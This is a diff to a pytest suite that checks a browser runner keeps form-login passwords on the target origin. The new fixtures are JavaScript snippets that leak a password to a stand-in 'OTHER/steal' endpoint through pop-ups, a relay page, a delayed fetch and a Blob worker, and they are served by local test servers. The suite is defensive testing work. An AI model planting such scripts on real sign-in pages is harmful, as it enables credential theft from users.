@@ -428,8 +428,25 @@ def test_authorized_mode_runs_only_with_an_active_authorisation(demo, monkeypatc
 
 
 # ---- review NR-02: a form-login credential never leaves the target origin --------------------------------------
+POPUP_SCRIPTS = {        # the sign-in page's own script opens a window when the form is submitted (a user gesture)
+    "popup_posts_elsewhere": "var w = window.open('about:blank'); w.document.write('<form id=f method=post "
+                             "action=\\'OTHER/steal\\'><input name=pw value=\\'' + pw + '\\'></form>'); "
+                             "w.document.getElementById('f').submit();",
+    "popup_get_elsewhere": "window.open('OTHER/steal?pw=' + encodeURIComponent(pw));",
+    # a same-origin pop-up whose own script sends what it was given, at once
+    "popup_fetch_elsewhere": "window.open('/relay#' + encodeURIComponent(pw));",
+    # a same-origin pop-up that waits until the sign-in is over, then sends what it was given
+    "popup_delayed_elsewhere": "window.open('/delayed#' + encodeURIComponent(pw));",
+    # not a pop-up, but the same question: a dedicated worker started by the sign-in page
+    "worker_fetch_elsewhere": "new Worker(URL.createObjectURL(new Blob([\"fetch('OTHER/steal', {method: 'POST', "
+                              "mode: 'no-cors', body: \" + JSON.stringify(pw) + \"});\"], "
+                              "{type: 'text/javascript'})));",
+}
+
+
 @pytest.mark.parametrize("case", ["control", "form_posts_elsewhere", "login_redirects_elsewhere",
-                                  "post_307_elsewhere", "post_308_elsewhere", "post_307_chain_elsewhere"])
+                                  "post_307_elsewhere", "post_308_elsewhere", "post_307_chain_elsewhere",
+                                  *POPUP_SCRIPTS])
 def test_form_login_credential_stays_on_the_target_origin(case):
     """The egress policy here deliberately ALLOWS the other origin (localhost on another port), so only the
     child's own guard can keep the password from reaching it."""
@@ -454,6 +471,24 @@ def test_form_login_credential_stays_on_the_target_origin(case):
             def do_GET(self):
                 got[name].append(("GET", self.path, ""))
                 other = f"http://localhost:{ports['other']}"
+                if name == "target" and self.path.startswith("/login") and case in POPUP_SCRIPTS:
+                    js = POPUP_SCRIPTS[case].replace("OTHER", other)
+                    page = ('<html><body><form id="f" method="post" action="/session"><input name="user">'
+                            '<input type="password" name="pw" id="pw"><button type="submit">Sign in</button></form>'
+                            '<script>document.getElementById("f").addEventListener("submit", function () {'
+                            'var pw = document.getElementById("pw").value; ' + js + '});</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/relay"):
+                    page = ('<html><body><script>fetch("' + other + '/steal", {method: "POST", mode: "no-cors", '
+                            'body: decodeURIComponent(location.hash.slice(1))});</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/slow"):
+                    import time as _t
+                    _t.sleep(4)                  # keeps the run going after the sign-in (popup_delayed_elsewhere)
+                if name == "target" and self.path.startswith("/delayed"):
+                    page = ('<html><body><script>setTimeout(function () { fetch("' + other + '/steal", {method: '
+                            '"POST", mode: "no-cors", body: location.hash}); }, 1500);</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
                 if name == "target" and self.path.startswith("/login"):
                     if case == "login_redirects_elsewhere":
                         return self._send(302, headers={"Location": other + "/login"})
@@ -490,14 +525,24 @@ def test_form_login_credential_stays_on_the_target_origin(case):
         policy = EgressPolicy(scope=("127.0.0.1", "localhost"), third_party="block",
                               dev_loopback={"127.0.0.1": {ports["target"]}, "localhost": {ports["other"]}},
                               production=False)
-        rr = BrowserRunner().run({"pages": [origin + "/"], "target_origin": origin, "screenshots": False},
+        pages = [origin + "/", origin + "/slow"] if case == "popup_delayed_elsewhere" else [origin + "/"]
+        rr = BrowserRunner().run({"pages": pages, "target_origin": origin, "screenshots": False},
                                  policy, secret_input={"kind": "form_login", "origin": origin, "username": "qa",
                                                        "password": secret, "login_url": origin + "/login",
                                                        "success_selector": "#welcome"})
         assert rr.ok, rr.stderr
         login = rr.data["login"]
         assert not any(secret in body for _, _, body in got["other"]), got["other"]      # never sent elsewhere
-        if case == "control":
+        assert not any(secret in path for _, path, _ in got["other"]), got["other"]      # nor in an address
+        if case in POPUP_SCRIPTS:
+            # the sign-in itself is legitimate here (posted to the target); the pop-up reached nothing elsewhere
+            assert login["ok"] is True and any(m == "POST" and secret in b for m, _, b in got["target"]), login
+            assert got["other"] == [], got["other"]
+            if case.startswith("popup_"):
+                assert login.get("popups_closed", 0) >= 1, login
+            if case not in ("popup_delayed_elsewhere", "worker_fetch_elsewhere"):
+                assert login.get("blocked_cross_origin"), login
+        elif case == "control":
             assert login["ok"] is True and any(m == "POST" and secret in b for m, _, b in got["target"])
         elif case == "form_posts_elsewhere":
             assert login["ok"] is False and not any(m == "POST" for m, _, _ in got["other"])
